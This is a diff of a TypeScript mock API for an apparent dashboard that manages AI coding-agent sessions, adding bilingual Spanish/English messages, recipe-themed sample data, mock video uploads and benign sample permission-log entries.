-      return 'Ana: Arrancamos con el estado de pagos.\nLuis: El reintento falla con el timeout viejo.\nAna: Lo subimos a 30 s.'
+      return charla
     },
     async getSubagentes() {
       await sleep(250)
       need()
       const t = Math.floor((Date.now() - mockStart) / 1000)
       return [
-        { id: 'a1b2c3d4', descripcion: 'Revisar los cambios del backend', tipo: 'general-purpose', modelo: 'sonnet', estado: 'trabajando', inicio: '', segundos: 95 + t, paso: 'Leyendo transcript.py', tokens: 48200 },
-        { id: 'e5f6a7b8', descripcion: 'Escribir las pruebas de la lista de agentes', tipo: 'general-purpose', modelo: 'haiku', estado: 'trabajando', inicio: '', segundos: 41 + t, paso: 'Corriendo: Corre las pruebas del frontend', tokens: 12900 },
-        { id: 'c9d0e1f2', descripcion: 'Buscar dónde se arma la pantalla del chat', tipo: 'Explore', modelo: 'sonnet', estado: 'termino', inicio: '', segundos: 132, paso: 'Terminó', tokens: 31000 },
+        { id: 'a1b2c3d4', descripcion: tx('Revisar los cambios del filtro de recetas', 'Review the recipe filter changes'), tipo: 'general-purpose', modelo: 'sonnet', estado: 'trabajando', inicio: '', segundos: 95 + t, paso: tx('Leyendo src/recetas/filtro.ts', 'Reading src/recetas/filtro.ts'), tokens: 48200 },
+        { id: 'e5f6a7b8', descripcion: tx('Escribir las pruebas de la lista de recetas', 'Write the tests for the recipe list'), tipo: 'general-purpose', modelo: 'haiku', estado: 'trabajando', inicio: '', segundos: 41 + t, paso: tx('Corriendo: pruebas de la lista de recetas', 'Running: recipe list tests'), tokens: 12900 },
+        { id: 'c9d0e1f2', descripcion: tx('Buscar dónde se arma la lista de compras', 'Find where the shopping list is built'), tipo: 'Explore', modelo: 'sonnet', estado: 'termino', inicio: '', segundos: 132, paso: tx('Terminó', 'Finished'), tokens: 31000 },
       ]
     },
     async getDigest(sid): Promise<Digest> {
       await sleep(500)
       need()
       const ag = board.workspaces.flatMap((w) => w.tabs.flatMap((t) => t.agents)).find((x) => x.session_id === sid)
-      return { title: ag?.title ?? 'Sesión', last_prompt: DIGEST_TURNS[2].text, turns: DIGEST_TURNS }
+      return { title: ag?.title ?? tx('Sesión', 'Session'), last_prompt: digestTurns(sid)[2].text, turns: digestTurns(sid) }
     },
     async getTranscript(sid, before, limit = 60) {
       await sleep(before == null ? 350 : 500)
       need()
       const ag = todos().find((x) => x.session_id === sid)
-      if (!ag) throw new ApiError(404, 'No existe esa sesión')
-      const all = transcriptFor(sid)
+      if (!ag) throw new ApiError(404, tx('Esa sesión no existe', 'That session does not exist'))
+      const all = transcriptFor(sid, ag)
       const end = Math.min(before ?? all.length, all.length)
       const start = Math.max(0, end - limit)
-      return { items: structuredClone(all.slice(start, end)), before: start > 0 ? start : null, title: ag.title, status: ag.status, pane_id: ag.pane_id, status_line: { model: 'Opus 5.5', ticket: 'ABC-123 - Contador carrito web', ctx_pct: 34, ctx_level: 'caution', vpn: 'up' } }
+      return { items: structuredClone(all.slice(start, end)), before: start > 0 ? start : null, title: ag.title, status: ag.status, pane_id: ag.pane_id, status_line: { model: 'Opus 5.5', ticket: ticketDe(sid), ctx_pct: 34, ctx_level: 'caution', vpn: 'up' } }
+    },
+    async getVideoEstado(id, signal) {
+      await sleep(80, signal)
+      need()
+      // "falla" en el nombre simula un video demasiado largo; si no, tarda unos 6 s en prepararse.
+      const desde = videoInicio.get(id) ?? Date.now()
+      if (id.includes('falla')) return { estado: 'error', progreso: 0, error: tx('El video supera los 10 minutos', 'The video is longer than 10 minutes') }
+      const p = Math.min(1, (Date.now() - desde) / 6000)
+      return p >= 1 ? { estado: 'listo', progreso: 1 } : { estado: 'preparando', progreso: Math.round(p * 100) / 100 }
     },
     async getVozEstado() {
       await sleep(120)
@@ -753,10 +799,10 @@ export function createMockApi(onUnauthorized: () => void): Api {
       need()
       const mode = new URLSearchParams(location.search).get('voz') ?? ''
       await sleep(mode === 'lento' ? 60_000 : vozLoaded ? 1800 : 3800, signal)
-      if (mode === 'ocupada') throw new ApiError(409, 'ya hay una transcripción en curso')
-      if (mode === 'error') throw new ApiError(500, 'falló la transcripción')
+      if (mode === 'ocupada') throw new ApiError(409, tx('Ya hay una transcripción en curso', 'A transcription is already running'))
+      if (mode === 'error') throw new ApiError(500, tx('Falló la transcripción', 'The transcription failed'))
       vozLoaded = true
-      const texto = mode === 'silencio' ? '' : 'revisá el contrato del endpoint de stock antes de tocar el módulo de reservas'
+      const texto = mode === 'silencio' ? '' : tx('revisá el formato de las fechas antes de tocar la lista de recetas', 'check the date format before touching the recipe list')
       return { texto, duracion: Math.max(1, audio.size / 4000), proceso: 1.8 }
     },
     async uploadFile(file, onProgress, signal) {
@@ -777,6 +823,11 @@ export function createMockApi(onUnauthorized: () => void): Api {
           r.onload = () => res(String(r.result))
           r.readAsDataURL(file)
         }))
+      }
+      if (['mp4', 'mov', 'webm'].includes(ext)) {
+        dataUrls.set(id, URL.createObjectURL(file))
+        videoInicio.set(id, Date.now())
+        return { id, name: file.name, size: file.size, kind: 'video' }
       }
       return { id, name: file.name, size: file.size, kind: ext === 'pdf' ? 'pdf' : ['png', 'jpg', 'jpeg', 'webp', 'gif', 'heic'].includes(ext) ? 'image' : 'text' }
     },
@@ -810,21 +861,25 @@ export function createMockApi(onUnauthorized: () => void): Api {
     async proponerVariante(body) {
       need()
       await sleep(250)
-      const msg: ChatMessage = { id: `a${Date.now()}`, role: 'assistant', text: ANSWER_ALT((body.destino_tipo ?? '').replace('_', ' ')), ts: new Date().toISOString() }
+      const msg: ChatMessage = { id: `a${Date.now()}`, role: 'assistant', text: altTraspaso(body.destino_tipo ?? ''), ts: new Date().toISOString() }
       history.push(msg)
       return msg
     },
     async executeMensaje(body) {
       need()
       await sleep(500)
-      if (sentIds.has(body.id)) throw new ApiError(409, 'Ya se mandó ese mensaje')
+      if (sentIds.has(body.id)) throw new ApiError(409, tx('Ya se mandó ese mensaje', 'That message was already sent'))
       sentIds.add(body.id)
       if (body.origen !== 'jefe') {
         const ag = agentOf(body.pane_id)
         if (ag?.session_id) {
           const sid = ag.session_id
-          const list = transcriptFor(sid)
-          const files = (body.adjuntos ?? []).map((id) => `/home/usuario/Proyectos/orquestador/data/uploads/${id}`)
+          const list = transcriptFor(sid, ag)
+          // Como el servidor: los videos llevan dónde están los cuadros y la transcripción.
+          const files = (body.adjuntos ?? []).map((id) => {
+            const p = `${UPLOADS}/${id}`
+            return /\.(mp4|mov|webm)$/.test(id) ? `${p} [video: 3 cuadros en ${p}.video/, el nombre dice el segundo, cuadro-0004s.jpg es el segundo 4; transcripción con marcas de tiempo en ${p}.video/transcripcion.txt]` : p
+          })
           const text = files.length ? (body.texto ? `${body.texto}${files.map((f) => ` (Adjunto: ${f})`).join('')}` : `Te paso ${files.join(', ')}`) : body.texto
           if (ag.status === 'working') {
             held.set(sid, [...(held.get(sid) ?? []), text])
@@ -834,7 +889,7 @@ export function createMockApi(onUnauthorized: () => void): Api {
         }
         return { ok: true, pane_id: body.pane_id, event: null }
       }
-      const event: ChatMessage = { id: `e${Date.now()}`, role: 'event', text: `Mensaje enviado a ${body.destino}`, ts: new Date().toISOString() }
+      const event: ChatMessage = { id: `e${Date.now()}`, role: 'event', text: tx(`Mensaje enviado a ${body.destino}`, `Message sent to ${body.destino}`), ts: new Date().toISOString() }
       history.push(event)
       return { ok: true, pane_id: body.pane_id, event }
     },
@@ -842,8 +897,8 @@ export function createMockApi(onUnauthorized: () => void): Api {
       await sleep(350)
       need()
       const ag = agentOf(paneId)
-      if (!ag) throw new ApiError(404, 'Esa sesión ya no está abierta')
-      if (ag.status !== 'working') throw new ApiError(409, 'La sesión no está trabajando')
+      if (!ag) throw new ApiError(404, tx('Esa sesión ya no está abierta', 'That session is no longer open'))
+      if (ag.status !== 'working') throw new ApiError(409, tx('La sesión no está trabajando', 'The session is not working'))
       ag.status = 'idle'
       ag.last_activity = new Date().toISOString()
       for (const w of board.workspaces) {
@@ -856,7 +911,7 @@ export function createMockApi(onUnauthorized: () => void): Api {
       if (queued?.length && ag.session_id) {
         held.delete(ag.session_id)
         const fresh = agentOf(paneId)!
-        answer(fresh, transcriptFor(ag.session_id), queued)
+        answer(fresh, transcriptFor(ag.session_id, ag), queued)
       }
     },
     async previewClose(tipo, targetId): Promise<ClosePreview> {
@@ -865,15 +920,15 @@ export function createMockApi(onUnauthorized: () => void): Api {
       return closePreview(tipo, targetId)
     },
     async accionGuardado() {
-      throw new ApiError(409, 'Ese cierre ya terminó')
+      throw new ApiError(409, tx('Ese cierre ya terminó', 'That close has already finished'))
     },
     async executeClose(body) {
       await sleep(900)
       need()
       if (closed.has(body.id)) return closed.get(body.id)!
       const p = closePreview(body.tipo, body.target_id)
-      if (p.bloqueantes.length) throw new ApiError(409, 'Frenala primero', null, p.bloqueantes)
-      if (p.huella !== body.huella) throw new ApiError(409, 'El tab cambió, revisalo de nuevo')
+      if (p.bloqueantes.length) throw new ApiError(409, tx('Frenala primero', 'Stop it first'), null, p.bloqueantes)
+      if (p.huella !== body.huella) throw new ApiError(409, tx('La pestaña cambió, revisala de nuevo', 'The tab changed, check it again'))
       const sesiones = p.panes.filter((x) => x.session_id).map((x) => ({ session_id: x.session_id, cwd: x.cwd, titulo: x.titulo }))
       const next = structuredClone(board)
       if (body.tipo === 'workspace') next.workspaces = next.workspaces.filter((w) => w.id !== body.target_id)
@@ -881,7 +936,7 @@ export function createMockApi(onUnauthorized: () => void): Api {
       board = { ...next, updated_at: new Date().toISOString() }
       emitBoard?.(structuredClone(board))
       const event: ChatMessage | null =
-        body.origen === 'jefe' ? { id: `e${Date.now()}`, role: 'event', text: `Cerré ${body.tipo} ${p.label}`, ts: new Date().toISOString() } : null
+        body.origen === 'jefe' ? { id: `e${Date.now()}`, role: 'event', text: tx(`Cerré ${body.tipo} ${p.label}`, `Closed ${body.tipo} ${p.label}`), ts: new Date().toISOString() } : null
       if (event) history.push(event)
       const res = { ok: true, sesiones, event }
       closed.set(body.id, res)
@@ -891,14 +946,14 @@ export function createMockApi(onUnauthorized: () => void): Api {
       await sleep(400)
       need()
       const ag = board.workspaces.flatMap((w) => w.tabs.flatMap((t) => t.agents)).find((x) => x.session_id === sid)
-      if (!ag) throw new ApiError(404, 'Esa sesión ya no está abierta')
+      if (!ag) throw new ApiError(404, tx('Esa sesión ya no está abierta', 'That session is no longer open'))
       if (ag.status !== 'blocked') return { tipo: 'ninguno' }
       const which = new URLSearchParams(location.search).get('dialog') ?? 'bash'
       if (which === 'pedido') {
         const p = mockPedidos.get('mock-p1')
         if (p) return normalizeDialog({ tipo: 'pedido', pedido: p })
       }
-      return normalizeDialog(MOCK_DIALOGS[which] ?? MOCK_DIALOGS.bash)
+      return normalizeDialog(dialogs[which] ?? dialogs.bash)
     },
     async getPregunta(sid) {
       await sleep(200)
@@ -923,8 +978,8 @@ export function createMockApi(onUnauthorized: () => void): Api {
       need()
       await sleep(1400)
       const ag = agentOf(body.pane_id)
-      if (!ag || ag.status !== 'blocked') throw new ApiError(409, 'La sesión ya no espera respuesta')
-      if (body.pin !== undefined && body.pin !== '1234') throw new ApiError(401, 'PIN incorrecto')
+      if (!ag || ag.status !== 'blocked') throw new ApiError(409, tx('La sesión ya no espera respuesta', 'The session is no longer waiting for an answer'))
+      if (body.pin !== undefined && body.pin !== '1234') throw new ApiError(401, tx('PIN incorrecto', 'Wrong PIN'))
       ag.status = 'working'
       ag.asks_user = false
       for (const w of board.workspaces) {
@@ -950,18 +1005,18 @@ export function createMockApi(onUnauthorized: () => void): Api {
             categoria: 'auto',
             quien: 'politica',
             regla_politica: 'bash:read-only',
-            motivo_politica: 'comandos de solo lectura',
+            motivo_politica: tx('comandos de solo lectura', 'read-only commands'),
             herramienta: 'Bash',
             entrada: { command: 'git status' },
             pane_id: 'mock-wG-p1',
             session_id: 'mock-s1',
-            sesion: 'Sesión demo',
+            sesion: tx('Sesión demo', 'Demo session'),
           },
           {
             hora: minsAgo(12),
             categoria: 'gris',
             regla_politica: 'read:sensitive',
-            motivo_politica: 'ruta fuera del repo',
+            motivo_politica: tx('ruta fuera del repo', 'path outside the repo'),
             herramienta: 'Read',
             entrada: { file_path: '/etc/hosts' },
             session_id: 'mock-s2',
@@ -971,11 +1026,11 @@ export function createMockApi(onUnauthorized: () => void): Api {
             hora: minsAgo(20),
             categoria: 'usuario',
             regla_politica: 'always-ask',
-            motivo_politica: 'edición en producción',
+            motivo_politica: tx('edición en producción', 'edit in production'),
             herramienta: 'Edit',
             entrada: { file_path: 'frontend/src/App.vue', old_string: 'a', new_string: 'b' },
             session_id: 'mock-s1',
-            sesion: 'Sesión demo',
+            sesion: tx('Sesión demo', 'Demo session'),
           },
           {
             hora: minsAgo(35),
@@ -984,17 +1039,17 @@ export function createMockApi(onUnauthorized: () => void): Api {
             herramienta: 'Write',
             entrada: { file_path: '/tmp/nota.txt', content: 'demo' },
             session_id: 'mock-s3',
-            sesion: 'Tienda demo',
+            sesion: tx('Tienda demo', 'Demo store'),
           },
           {
             hora: minsAgo(40),
             categoria: 'gris',
             regla_politica: 'bash:deploy',
-            motivo_politica: 'comando con side effects',
+            motivo_politica: tx('comando con efectos secundarios', 'command with side effects'),
             herramienta: 'Bash',
             entrada: { command: 'npm run deploy' },
             session_id: 'mock-s4',
-            sesion: 'Deploy · staging',
+            sesion: tx('Despliegue · staging', 'Deploy · staging'),
           },
         ],
       }
@@ -1003,11 +1058,11 @@ export function createMockApi(onUnauthorized: () => void): Api {
       need()
       await sleep(400)
       const p = mockPedidos.get(id)
-      if (!p) throw new ApiError(404, 'No existe')
-      if (p.estado !== 'abierto' && p.estado !== 'enviando') throw new ApiError(409, 'el pedido ya no espera')
+      if (!p) throw new ApiError(404, tx('No existe', 'It does not exist'))
+      if (p.estado !== 'abierto' && p.estado !== 'enviando') throw new ApiError(409, tx('El pedido ya no espera', 'The request is no longer waiting'))
       if (req.accion === 'siempre') {
-        if (req.pin !== undefined && req.pin !== '1234') throw new ApiError(401, 'PIN incorrecto')
-        if (!p.regla || req.huella_regla !== p.regla.huella) throw new ApiError(409, 'la regla cambió')
+        if (req.pin !== undefined && req.pin !== '1234') throw new ApiError(401, tx('PIN incorrecto', 'Wrong PIN'))
+        if (!p.regla || req.huella_regla !== p.regla.huella) throw new ApiError(409, tx('La regla cambió', 'The rule changed'))
         p.estado = 'siempre'
       } else if (req.accion === 'permitir') p.estado = 'permitido'
       else p.estado = 'rechazado'
@@ -1017,8 +1072,8 @@ export function createMockApi(onUnauthorized: () => void): Api {
     async getHandoff(name) {
       await sleep(450)
       need()
-      if (!/^[a-z0-9][a-z0-9-]{0,80}\.md$/.test(name)) throw new ApiError(404, 'No existe')
-      return BRIEF
+      if (!/^[a-z0-9][a-z0-9-]{0,80}\.md$/.test(name)) throw new ApiError(404, tx('No existe', 'It does not exist'))
+      return briefMock()
     },
     async revokeAll() {
       await sleep(300)
